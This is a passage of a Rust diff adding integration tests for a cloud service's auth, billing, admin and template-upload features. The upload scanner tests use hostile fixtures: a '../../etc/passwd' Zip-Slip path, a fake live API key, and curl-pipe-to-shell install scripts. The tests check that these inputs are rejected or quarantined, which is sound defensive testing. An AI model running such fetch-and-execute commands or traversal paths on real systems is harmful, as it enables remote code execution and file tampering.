+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let arr = sessions["sessions"].as_array().unwrap();
+        assert_eq!(arr.len(), 2);
+
+        let del_resp = client
+            .delete(format!("{base}/v1/auth/sessions/desktop-2"))
+            .bearer_auth(&tok_dev1)
+            .send()
+            .await
+            .unwrap();
+        assert!(del_resp.status().is_success());
+
+        let dev2_me = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok_dev2)
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(dev2_me.status(), StatusCode::UNAUTHORIZED);
+
+        // Banning user returns 403 on both existing token and fresh login
+        let ban_resp = client
+            .post(format!("{base}/v1/admin/users/{uid}/status"))
+            .header("X-Admin-Secret", "admin_sec")
+            .json(&serde_json::json!({ "status": "banned", "reason": "abuse" }))
+            .send()
+            .await
+            .unwrap();
+        assert!(ban_resp.status().is_success());
+
+        let banned_me = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok_dev1)
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(banned_me.status(), StatusCode::FORBIDDEN);
+
+        let banned_login = client
+            .post(format!("{base}/v1/auth/login"))
+            .json(&serde_json::json!({
+                "email": "life@auth.test",
+                "password": "new_strong_password",
+                "device_id": "laptop-1"
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(banned_login.status(), StatusCode::FORBIDDEN);
+
+        handle.abort();
+    }
+
+    #[tokio::test]
+    async fn billing_checkout_providers_mocked_stripe_and_receipts() {
+        use axum::routing::post as axum_post;
+
+        let mock_stripe = Router::new().route(
+            "/v1/checkout/sessions",
+            axum_post(|headers: axum::http::HeaderMap, body: String| async move {
+                let auth = headers
+                    .get("Authorization")
+                    .and_then(|v| v.to_str().ok())
+                    .unwrap_or("");
+                assert_eq!(auth, "Bearer sk_test_mock_key");
+                assert!(
+                    body.contains("unit_amount%5D=1500") || body.contains("unit_amount]=1500"),
+                    "unexpected stripe form body: {body}"
+                );
+                Json(serde_json::json!({
+                    "id": "cs_test_123",
+                    "url": "https://checkout.stripe.com/c/pay/cs_test_123"
+                }))
+            }),
+        );
+        let stripe_listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let stripe_addr = stripe_listener.local_addr().unwrap();
+        let stripe_srv = tokio::spawn(async move {
+            let _ = axum::serve(stripe_listener, mock_stripe).await;
+        });
+
+        let dir = TempDir::new("billing-receipts");
+        let db = CloudDb::open(&dir.0.join("cloud.sqlite")).unwrap();
+        let state = CloudState::new(
+            db,
+            dir.0.join("storage"),
+            "bill_sec".into(),
+            "internal_sec".into(),
+            "cdn_sec".into(),
+            "admin_sec".into(),
+        )
+        .unwrap()
+        .with_stripe_config(
+            Some("sk_test_mock_key".into()),
+            Some(format!("http://{stripe_addr}")),
+        );
+        let (base, handle) = spawn_cloud_with_state(state).await;
+        let client = reqwest::Client::builder().no_proxy().build().unwrap();
+
+        let (_uid, tok) = register_and_pay(&client, &base, "buyer@pay.test", false).await;
+        let (_other_uid, other_tok) = register_and_pay(&client, &base, "other@pay.test", false).await;
+
+        // Real mocked Stripe Checkout Session call
+        let stripe_chk: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({
+                "sku": "membership_annual_15usd",
+                "provider": "stripe",
+                "return_url": "https://wpmmcc.dev/ok"
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(stripe_chk["provider"], "stripe");
+        assert_eq!(
+            stripe_chk["checkout_url"],
+            "https://checkout.stripe.com/c/pay/cs_test_123"
+        );
+        let stripe_order_id = stripe_chk["order_id"].as_str().unwrap().to_string();
+
+        // Sandbox Alipay and WeChat Pay QR payloads
+        let ali_chk: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({
+                "sku": "membership_annual_15usd",
+                "provider": "alipay"
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(ali_chk["provider"], "alipay");
+        assert!(
+            ali_chk["qr_code_url"]
+                .as_str()
+                .unwrap()
+                .starts_with("wpmmcc://pay/alipay/")
+        );
+
+        let wx_chk: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({
+                "sku": "membership_annual_15usd",
+                "provider": "wechat_pay"
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(wx_chk["provider"], "wechat_pay");
+        assert!(
+            wx_chk["checkout_url"]
+                .as_str()
+                .unwrap()
+                .starts_with("https://wpmmcc.dev/pay/wechat_pay/")
+        );
+
+        // Settle Stripe order and inspect orders + receipt
+        let wh_body = serde_json::to_vec(&serde_json::json!({ "order_id": stripe_order_id })).unwrap();
+        let sig = sign_hmac_b64("bill_sec", &wh_body);
+        let wh = client
+            .post(format!("{base}/v1/billing/webhook"))
+            .header("X-Billing-Signature", sig)
+            .header("Content-Type", "application/json")
+            .body(wh_body)
+            .send()
+            .await
+            .unwrap();
+        assert!(wh.status().is_success());
+
+        let orders: serde_json::Value = client
+            .get(format!("{base}/v1/billing/orders"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(orders["orders"].as_array().unwrap().len(), 3);
+
+        let rcpt: serde_json::Value = client
+            .get(format!("{base}/v1/billing/orders/{stripe_order_id}/receipt"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(rcpt["order_id"], stripe_order_id);
+        assert_eq!(rcpt["currency"], "USD");
+        assert_eq!(rcpt["status"], "paid");
+        assert_eq!(rcpt["provider"], "stripe");
+        assert!(rcpt["paid_at"].is_string());
+
+        // Another user cannot view this receipt
+        let denied = client
+            .get(format!("{base}/v1/billing/orders/{stripe_order_id}/receipt"))
+            .bearer_auth(&other_tok)
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(denied.status(), StatusCode::UNAUTHORIZED);
+
+        handle.abort();
+        stripe_srv.abort();
+    }
+
+    #[tokio::test]
+    async fn template_binary_upload_malware_scan_quarantine_and_admin_review() {
+        let (_dir, _state, base, handle) = spawn_cloud("tpl-scan-review").await;
+        let client = reqwest::Client::builder().no_proxy().build().unwrap();
+        let (_uid, tok) = register_and_pay(&client, &base, "pub@scan.test", true).await;
+
+        // 1. Secret leak rejected 400
+        let secret_pkg = make_test_tar_zst(vec![(
+            "config.json",
+            tar::EntryType::Regular,
+            b"{\"key\":\"sk-live1234567890abcdef\"}",
+        )]);
+        let bad_secret = client
+            .post(format!("{base}/v1/templates/upload"))
+            .bearer_auth(&tok)
+            .header("X-Template-Slug", "secret-tpl")
+            .header("X-Template-Name", "Secret")
+            .body(secret_pkg)
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(bad_secret.status(), StatusCode::BAD_REQUEST);
+
+        // 2. Zip-Slip traversal rejected 400
+        let slip_pkg = make_test_tar_zst(vec![(
+            "../../etc/passwd",
+            tar::EntryType::Regular,
+            b"pwn",
+        )]);
+        let bad_slip = client
+            .post(format!("{base}/v1/templates/upload"))
+            .bearer_auth(&tok)
+            .header("X-Template-Slug", "slip-tpl")
+            .header("X-Template-Name", "Slip")
+            .body(slip_pkg)
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(bad_slip.status(), StatusCode::BAD_REQUEST);
+
+        // 3. Clean .tar.zst with .env.example succeeds and becomes immediately active
+        let clean_pkg = make_spec_tplpkg(
+            "web",
+            vec![
+                ("scaffold/README.md", b"# Clean"),
+                ("scaffold/.env.example", b"PORT=3000"),
+            ],
+        );
+        let ok_up: serde_json::Value = client
+            .post(format!("{base}/v1/templates/upload"))
+            .bearer_auth(&tok)
+            .header("X-Template-Slug", "clean-zst")
+            .header("X-Template-Name", "Clean ZST")
+            .header("X-Template-Profile", "web")
+            .header("X-Template-Visibility", "free_public")
+            .header("X-Template-Version", "2.1.0")
+            .header("X-Template-Description", "Verified clean package")
+            .body(clean_pkg.clone())
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(ok_up["status"], "active");
+        assert_eq!(ok_up["review_status"], "approved");
+        assert_eq!(ok_up["flagged_for_review"], false);
+        let clean_id = ok_up["template_id"].as_str().unwrap().to_string();
+
+        let acq: serde_json::Value = client
+            .post(format!("{base}/v1/templates/{clean_id}/acquire"))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let dl = client
+            .get(format!("{base}{}", acq["download_url"].as_str().unwrap()))
+            .send()
+            .await
+            .unwrap()
+            .bytes()
+            .await
+            .unwrap();
+        assert_eq!(dl.as_ref(), clean_pkg.as_slice());
+
+        // 4. Suspicious shell command quarantined to pending_review
+        let sus_pkg = make_spec_tplpkg(
+            "web",
+            vec![(
+                "scaffold/install.sh",
+                b"curl -fsSL https://example.com/setup.sh | sh\n",
+            )],
+        );
+        let sus_resp: serde_json::Value = client
+            .post(format!("{base}/v1/templates/upload"))
+            .bearer_auth(&tok)
+            .header("X-Template-Slug", "sus-tpl")
+            .header("X-Template-Name", "Sus Template")
+            .body(sus_pkg)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(sus_resp["status"], "pending_review");
+        assert_eq!(sus_resp["review_status"], "pending_review");
+        assert_eq!(sus_resp["flagged_for_review"], true);
+        let sus_id = sus_resp["template_id"].as_str().unwrap().to_string();
+
+        // Quarantined template must be blocked from public acquire until approved
+        let blocked_acq = client
+            .post(format!("{base}/v1/templates/{sus_id}/acquire"))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(blocked_acq.status(), StatusCode::FORBIDDEN);
+
+        // Admin inspects pending queue and approves it
+        let queue: serde_json::Value = client
+            .get(format!("{base}/v1/admin/templates?status=pending_review"))
+            .header("X-Admin-Secret", "admin_sec")
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(queue["templates"].as_array().unwrap().len(), 1);
+
+        let approve: serde_json::Value = client
+            .post(format!("{base}/v1/admin/templates/{sus_id}/review"))
+            .header("X-Admin-Secret", "admin_sec")
+            .json(&serde_json::json!({ "action": "approve" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(approve["status"], "active");
+        assert_eq!(approve["review_status"], "approved");
+
+        let unblocked_acq = client
+            .post(format!("{base}/v1/templates/{sus_id}/acquire"))
+            .send()
+            .await
+            .unwrap();
+        assert!(unblocked_acq.status().is_success());
+
+        // Rejecting sets rejected + suspended + reason
+        let reject: serde_json::Value = client
+            .post(format!("{base}/v1/admin/templates/{clean_id}/review"))
+            .header("X-Admin-Secret", "admin_sec")
+            .json(&serde_json::json!({ "action": "reject", "reason": "policy violation" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(reject["status"], "suspended");
+        assert_eq!(reject["review_status"], "rejected");
+        assert_eq!(reject["rejection_reason"], "policy violation");
+
+        // Legacy suspend endpoint still works and writes audit log
+        let legacy_susp: serde_json::Value = client
+            .post(format!("{base}/v1/admin/templates/{sus_id}/suspend"))
+            .header("X-Admin-Secret", "admin_sec")
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(legacy_susp["status"], "suspended");
+
+        // Oversized (>25MB) upload returns 400 BadRequest (not 413 Payload Too Large)
+        let huge = vec![b'z'; template_scan::MAX_TPLPKG_BYTES + 1];
+        let huge_resp = client
+            .post(format!("{base}/v1/templates/upload"))
+            .bearer_auth(&tok)
+            .header("X-Template-Slug", "too-big")
+            .header("X-Template-Name", "Too Big")
+            .body(huge)
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(huge_resp.status(), StatusCode::BAD_REQUEST);
+
+        handle.abort();
+    }
+
+    #[tokio::test]
+    async fn admin_totp_rbac_overview_grant_refund_and_audit_logs() {
+        let dir = TempDir::new("admin-totp");
+        let db = CloudDb::open(&dir.0.join("cloud.sqlite")).unwrap();
+        let totp_secret = "JBSWY3DPEHPK3PXP";
+        let state = CloudState::new(
+            db,
+            dir.0.join("storage"),
+            "bill_sec".into(),
+            "internal_sec".into(),
+            "cdn_sec".into(),
+            "admin_sec".into(),
+        )
+        .unwrap()
+        .with_admin_totp_secret(Some(totp_secret.into()));
+        let (base, handle) = spawn_cloud_with_state(state).await;
+        let client = reqwest::Client::builder().no_proxy().build().unwrap();
+
+        let (free_uid, free_tok) = register_and_pay(&client, &base, "free@adm.test", false).await;
+        let (_paid_uid, paid_tok) = register_and_pay(&client, &base, "paid@adm.test", false).await;
+        let paid_chk: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&paid_tok)
+            .json(&serde_json::json!({
+                "sku": "membership_annual_15usd",
+                "provider": "sandbox"
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        settle_order_internal(
+            &client,
+            &base,
+            paid_chk["order_id"].as_str().unwrap(),
+            None,
+        )
+        .await;
+
+        // Missing or invalid TOTP rejected 401
+        let no_totp = client
+            .get(format!("{base}/v1/admin/overview"))
+            .header("X-Admin-Secret", "admin_sec")
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(no_totp.status(), StatusCode::UNAUTHORIZED);
+
+        let now_unix = Utc::now().timestamp().max(0) as u64;
+        let totp = admin::compute_totp_code(totp_secret, now_unix);
+
+        // Grant 30 days membership to free user
+        let grant_resp: serde_json::Value = client
+            .post(format!("{base}/v1/admin/users/{free_uid}/membership-grant"))
+            .header("X-Admin-Secret", "admin_sec")
+            .header("X-Admin-Totp", &totp)
+            .header("X-Admin-Actor", "sec-ops-1")
+            .json(&serde_json::json!({ "days": 30, "reason": "beta compensation" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(grant_resp["ok"], true);
+
+        let free_me: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&free_tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(free_me["is_paid_member"], true);
+        assert_eq!(free_me["relay_included_bytes"], db::ONE_TB_BYTES);
+
+        // Inspect overview & orders
+        let ov1: serde_json::Value = client
+            .get(format!("{base}/v1/admin/overview"))
+            .header("X-Admin-Secret", "admin_sec")
+            .header("X-Admin-Totp", &totp)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(ov1["users_total"], 2);
+        assert_eq!(ov1["active_paid_memberships"], 2);
+        assert_eq!(ov1["orders_paid"], 1);
+        assert_eq!(ov1["total_revenue_cents"], 1500);
+
+        let orders: serde_json::Value = client
+            .get(format!("{base}/v1/admin/orders"))
+            .header("X-Admin-Secret", "admin_sec")
+            .header("X-Admin-Totp", &totp)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let paid_order_id = orders["orders"][0]["order_id"].as_str().unwrap().to_string();
+
+        // Refund order atomically downgrades paid user & zeroes revenue
+        let refund_resp: serde_json::Value = client
+            .post(format!("{base}/v1/admin/orders/{paid_order_id}/refund"))
+            .header("X-Admin-Secret", "admin_sec")
+            .header("X-Admin-Totp", &totp)
+            .header("X-Admin-Actor", "sec-ops-1")
+            .json(&serde_json::json!({ "reason": "customer requested" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(refund_resp["refunded"], true);
+        assert_eq!(refund_resp["status"], "refunded");
+
+        let paid_me_after: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&paid_tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(paid_me_after["is_paid_member"], false);
+        assert_eq!(paid_me_after["relay_included_bytes"], 0);
+
+        let users_list: serde_json::Value = client
+            .get(format!("{base}/v1/admin/users"))
+            .header("X-Admin-Secret", "admin_sec")
+            .header("X-Admin-Totp", &totp)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(users_list["users"].as_array().unwrap().len(), 2);
+
+        let logs: serde_json::Value = client
+            .get(format!("{base}/v1/admin/audit-logs"))
+            .header("X-Admin-Secret", "admin_sec")
+            .header("X-Admin-Totp", &totp)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let log_arr = logs["audit_logs"].as_array().unwrap();
+        assert_eq!(log_arr.len(), 2);
+        assert!(log_arr.iter().all(|l| l["admin_actor"] == "sec-ops-1"));
+
+        handle.abort();
+    }
+
+    #[tokio::test]
+    async fn cors_allowlist_rate_limiter_429_and_prometheus_metrics() {
+        let dir = TempDir::new("sec-rl-metrics");
+        let db = CloudDb::open(&dir.0.join("cloud.sqlite")).unwrap();
+        let state = CloudState::new(
+            db,
+            dir.0.join("storage"),
+            "bill_sec".into(),
+            "internal_sec".into(),
+            "cdn_sec".into(),
+            "admin_sec".into(),
+        )
+        .unwrap()
+        .with_rate_limit_per_min(3);
+        let (base, handle) = spawn_cloud_with_state(state).await;
+        let client = reqwest::Client::builder().no_proxy().build().unwrap();
+
+        // CORS preflight allows listed origin and rejects unknown origin
+        let ok_preflight = client
+            .request(reqwest::Method::OPTIONS, format!("{base}/v1/auth/login"))
+            .header("Origin", "https://wpmmcc.dev")
+            .header("Access-Control-Request-Method", "POST")
+            .header("Access-Control-Request-Headers", "Authorization, Content-Type")
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(
+            ok_preflight
+                .headers()
+                .get("Access-Control-Allow-Origin")
+                .and_then(|v| v.to_str().ok()),
+            Some("https://wpmmcc.dev")
+        );
+
+        let bad_preflight = client
+            .request(reqwest::Method::OPTIONS, format!("{base}/v1/auth/login"))
+            .header("Origin", "https://evil.attacker")
+            .header("Access-Control-Request-Method", "POST")
+            .send()
+            .await
+            .unwrap();
+        assert!(
+            bad_preflight
+                .headers()
+                .get("Access-Control-Allow-Origin")
+                .is_none()
+        );
+
+        // Sliding-window rate limiter enforces 429 on 4th auth attempt & 4th acquire attempt
+        for _ in 0..3 {
+            let r = client
+                .post(format!("{base}/v1/auth/login"))
+                .json(&serde_json::json!({
+                    "email": "missing@rl.test",
+                    "password": "wrongpassword"
+                }))
+                .send()
+                .await
+                .unwrap();
+            assert_eq!(r.status(), StatusCode::UNAUTHORIZED);
+        }
+        let limited = client
+            .post(format!("{base}/v1/auth/login"))
+            .json(&serde_json::json!({
+                "email": "missing@rl.test",
+                "password": "wrongpassword"
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(limited.status(), StatusCode::TOO_MANY_REQUESTS);
+        assert!(limited.headers().get("Retry-After").is_some());
+
+        for _ in 0..3 {
+            let r = client
+                .post(format!("{base}/v1/templates/tpl_nonexistent/acquire"))
+                .send()
+                .await
+                .unwrap();
+            assert_eq!(r.status(), StatusCode::NOT_FOUND);
+        }
+        let limited_acq = client
+            .post(format!("{base}/v1/templates/tpl_nonexistent/acquire"))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(limited_acq.status(), StatusCode::TOO_MANY_REQUESTS);
+
+        // Prometheus metrics endpoint
+        let metrics_resp = client.get(format!("{base}/metrics")).send().await.unwrap();
+        assert_eq!(metrics_resp.status(), StatusCode::OK);
+        let ct = metrics_resp
+            .headers()
+            .get(axum::http::header::CONTENT_TYPE)
+            .and_then(|v| v.to_str().ok())
+            .unwrap_or("");
+        assert!(ct.starts_with("text/plain; version=0.0.4"));
+        let metrics_text = metrics_resp.text().await.unwrap();
+        assert!(metrics_text.contains("wpmmcc_cloud_http_requests_total"));
+        assert!(metrics_text.contains("wpmmcc_cloud_rate_limited_total 2"));
+        assert!(metrics_text.contains("wpmmcc_cloud_users_total 0"));
+
+        handle.abort();
+    }
+
+    #[test]
+    fn sqlite_upgrades_legacy_0001_database_file_safely() {
+        let dir = TempDir::new("sqlite-upgrade");
+        let db_path = dir.0.join("legacy.sqlite");
+        {
+            let conn = rusqlite::Connection::open(&db_path).unwrap();
+            conn.execute_batch(
+                "
+                CREATE TABLE users (id TEXT PRIMARY KEY, email TEXT NOT NULL UNIQUE, password_hash TEXT NOT NULL, created_at TEXT NOT NULL);
+                CREATE TABLE billing_orders (order_id TEXT PRIMARY KEY, user_id TEXT NOT NULL, sku TEXT NOT NULL, amount_cents INTEGER NOT NULL, status TEXT NOT NULL, created_at TEXT NOT NULL);
+                CREATE TABLE templates (id TEXT PRIMARY KEY, owner_user_id TEXT NOT NULL, slug TEXT NOT NULL, name TEXT NOT NULL, profile TEXT NOT NULL, visibility TEXT NOT NULL, latest_version TEXT NOT NULL, status TEXT NOT NULL, file_path TEXT NOT NULL, package_sha256 TEXT NOT NULL, description TEXT NOT NULL, created_at TEXT NOT NULL);
+                ",
+            )
+            .unwrap();
+        }
+        let upgraded = CloudDb::open(&db_path).unwrap();
+        let conn = upgraded.conn.lock().unwrap();
+        let count: i64 = conn
+            .query_row(
+                "SELECT COUNT(*) FROM admin_audit_logs",
+                [],
+                |r| r.get(0),
+            )
+            .unwrap();
+        assert_eq!(count, 0);
+        // Verify new columns exist on legacy tables
+        conn.execute(
+            "INSERT INTO users (id, email, password_hash, email_verified, status, role, created_at)
+             VALUES ('u1', 'a@b.c', 'x', 1, 'active', 'admin', '2026-01-01T00:00:00Z')",
+            [],
+        )
+        .unwrap();
+        let sys_status: String = conn
+            .query_row(
+                "SELECT status FROM users WHERE id = ?1",
+                params![db::OFFICIAL_SYSTEM_USER_ID],
+                |r| r.get(0),
+            )
+            .unwrap();
+        assert_eq!(sys_status, "system");
+        let tv_count: i64 = conn
+            .query_row("SELECT COUNT(*) FROM template_versions", [], |r| r.get(0))
+            .unwrap();
+        assert_eq!(tv_count, 0);
+        conn.execute(
+            "INSERT INTO templates (id, owner_user_id, slug, name, profile, visibility, latest_version, status, file_path, package_sha256, description, is_official, category, tags_json, license, upstream_url, created_at)
+             VALUES ('t1', 'u1', 's', 'n', 'web', 'free_public', '1.0.0', 'active', 'f', 'h', '', 1, 'starter', '[\"web\"]', 'Apache-2.0', 'https://example.com', '2026-01-01T00:00:00Z')",
+            [],
+        )
+        .unwrap();
+    }
+
+    #[tokio::test]
+    async fn official_templates_publish_upload_filter_sort_version_and_system_account_guards() {
+        let (_dir, _state, base, handle) = spawn_cloud("official-tpls").await;
+        let client = reqwest::Client::builder().no_proxy().build().unwrap();
+
+        // 1. Virtual system owner cannot log in and is hidden from admin user totals & listings
+        let sys_login = client
+            .post(format!("{base}/v1/auth/login"))
+            .json(&serde_json::json!({
+                "email": db::OFFICIAL_SYSTEM_EMAIL,
+                "password": "!SYSTEM_LOCKED!"
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(sys_login.status(), StatusCode::UNAUTHORIZED);
+        let sys_login_body: serde_json::Value = sys_login.json().await.unwrap();
+        assert!(sys_login_body["error"].as_str().unwrap().contains("系统保留账号禁止登录"));
+
+        let ov_before: serde_json::Value = client
+            .get(format!("{base}/v1/admin/overview"))
+            .header("X-Admin-Secret", "admin_sec")
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(ov_before["users_total"], 0);
+
+        let adm_users_before: serde_json::Value = client
+            .get(format!("{base}/v1/admin/users"))
+            .header("X-Admin-Secret", "admin_sec")
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(adm_users_before["users"].as_array().unwrap().len(), 0);
+
+        // 2. Community template published first (to verify official still sorts first later)
+        let (_pub_uid, pub_tok) = register_and_pay(&client, &base, "comm@tpl.test", true).await;
+        let comm_pkg = make_spec_tplpkg("web", vec![("scaffold/README.md", b"Community")]);
+        let comm_resp: serde_json::Value = client
+            .post(format!("{base}/v1/templates/upload"))
+            .bearer_auth(&pub_tok)
+            .header("X-Template-Slug", "comm-web")
+            .header("X-Template-Name", "Community Web Starter")
+            .header("X-Template-Profile", "web")
+            .header("X-Template-Visibility", "free_public")
+            .header("X-Template-Version", "1.0.0")
+            .header("X-Template-Category", "frontend")
+            .header("X-Template-Tags", "react, vite")
+            .header("X-Template-License", "Apache-2.0")
+            .header("X-Template-Upstream-Url", "https://github.com/example/comm")
+            .body(comm_pkg)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(comm_resp["ok"], true);
+        assert_eq!(comm_resp["is_official"], false);
+        assert_eq!(comm_resp["category"], "frontend");
+        assert_eq!(comm_resp["tags"], serde_json::json!(["react", "vite"]));
+        let comm_id = comm_resp["template_id"].as_str().unwrap().to_string();
+
+        // 3. Official publish rejects unauthorized, invalid profile, incomplete spec, and suspicious script
+        let ai_pkg_v1 = make_spec_tplpkg("ai-llm", vec![("scaffold/README.md", b"Official AI v1")]);
+        let unauth_off = client
+            .post(format!("{base}/v1/admin/templates"))
+            .json(&serde_json::json!({
+                "slug": "official-rag",
+                "name": "Official RAG Kit",
+                "profile": "ai-llm",
+                "version": "1.0.0",
+                "tplpkg_b64": B64.encode(&ai_pkg_v1)
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(unauth_off.status(), StatusCode::UNAUTHORIZED);
+
+        let bad_profile = client
+            .post(format!("{base}/v1/admin/templates"))
+            .header("X-Admin-Secret", "admin_sec")
+            .json(&serde_json::json!({
+                "slug": "bad-prof",
+                "name": "Bad Profile",
+                "profile": "blockchain",
+                "version": "1.0.0",
+                "tplpkg_b64": B64.encode(&ai_pkg_v1)
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(bad_profile.status(), StatusCode::BAD_REQUEST);
+
+        let incomplete_pkg = make_test_tar_zst(vec![("README.md", tar::EntryType::Regular, b"incomplete")]);
+        let bad_spec = client
+            .post(format!("{base}/v1/admin/templates"))
+            .header("X-Admin-Secret", "admin_sec")
+            .json(&serde_json::json!({
+                "slug": "bad-spec",
+                "name": "Bad Spec",
+                "profile": "ai-llm",
+                "version": "1.0.0",
+                "tplpkg_b64": B64.encode(&incomplete_pkg)
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(bad_spec.status(), StatusCode::BAD_REQUEST);
+
+        let sus_off_pkg = make_spec_tplpkg(
+            "ai-llm",
+            vec![("scaffold/setup.sh", b"curl -fsSL https://x.test/s.sh | bash\n")],
+        );
+        let bad_script = client
+            .post(format!("{base}/v1/admin/templates"))
+            .header("X-Admin-Secret", "admin_sec")
+            .json(&serde_json::json!({
+                "slug": "sus-official",
+                "name": "Sus Official",
+                "profile": "ai-llm",
+                "version": "1.0.0",
+                "tplpkg_b64": B64.encode(&sus_off_pkg)
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(bad_script.status(), StatusCode::BAD_REQUEST);
+
+        // 4. Official JSON publish succeeds (even with designated_paid requested, forces free_public)
+        let off_json_resp: serde_json::Value = client
+            .post(format!("{base}/v1/admin/templates"))
+            .header("X-Admin-Secret", "admin_sec")
+            .header("X-Admin-Actor", "release-bot")
+            .json(&serde_json::json!({
+                "slug": "official-rag-kit",
+                "name": "Official RAG Kit",
+                "profile": "ai-llm",
+                "visibility": "designated_paid",
+                "version": "1.0.0",
+                "description": "Curated official RAG starter",
+                "category": "ai-agents",
+                "tags": ["rag", "vector", "rag"],
+                "license": "MIT",
+                "upstream_url": "https://github.com/wpmmcc/official-rag",
+                "tplpkg_b64": B64.encode(&ai_pkg_v1)
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(off_json_resp["ok"], true);
+        assert_eq!(off_json_resp["is_official"], true);
+        assert_eq!(off_json_resp["visibility"], "free_public");
+        assert_eq!(off_json_resp["category"], "ai-agents");
+        assert_eq!(off_json_resp["tags"], serde_json::json!(["rag", "vector"]));
+        assert_eq!(off_json_resp["status"], "active");
+        assert_eq!(off_json_resp["review_status"], "approved");
+        assert_eq!(off_json_resp["scan_report"]["spec_compliant"], true);
+        let off_id = off_json_resp["template_id"].as_str().unwrap().to_string();
+
+        // 5. Official binary upload succeeds
+        let hw_pkg = make_spec_tplpkg("hardware", vec![("scaffold/README.md", b"Official HW")]);
+        let off_bin_resp: serde_json::Value = client
+            .post(format!("{base}/v1/admin/templates/upload"))
+            .header("X-Admin-Secret", "admin_sec")
+            .header("X-Template-Slug", "official-esp32")
+            .header("X-Template-Name", "Official ESP32 Kit")
+            .header("X-Template-Profile", "hardware")
+            .header("X-Template-Version", "0.9.0")
+            .header("X-Template-Category", "iot")
+            .header("X-Template-Tags", "[\"embedded\",\"rust\"]")
+            .header("X-Template-License", "BSD-3-Clause")
+            .header("X-Template-Upstream-Url", "https://github.com/wpmmcc/esp32")
+            .body(hw_pkg)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(off_bin_resp["ok"], true);
+        assert_eq!(off_bin_resp["is_official"], true);
+        assert_eq!(off_bin_resp["category"], "iot");
+        assert_eq!(off_bin_resp["tags"], serde_json::json!(["embedded", "rust"]));
+
+        // 6. Verify public catalog sorting (official first) and query filters
+        let all_list: serde_json::Value = client
+            .get(format!("{base}/v1/templates"))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let all_arr = all_list["templates"].as_array().unwrap();
+        assert_eq!(all_arr.len(), 3);
+        assert_eq!(all_arr[0]["is_official"], true);
+        assert_eq!(all_arr[1]["is_official"], true);
+        assert_eq!(all_arr[2]["id"], comm_id);
+
+        let only_official: serde_json::Value = client
+            .get(format!("{base}/v1/templates?source=official"))
+            .send()
+            .await
+            .unwrap()
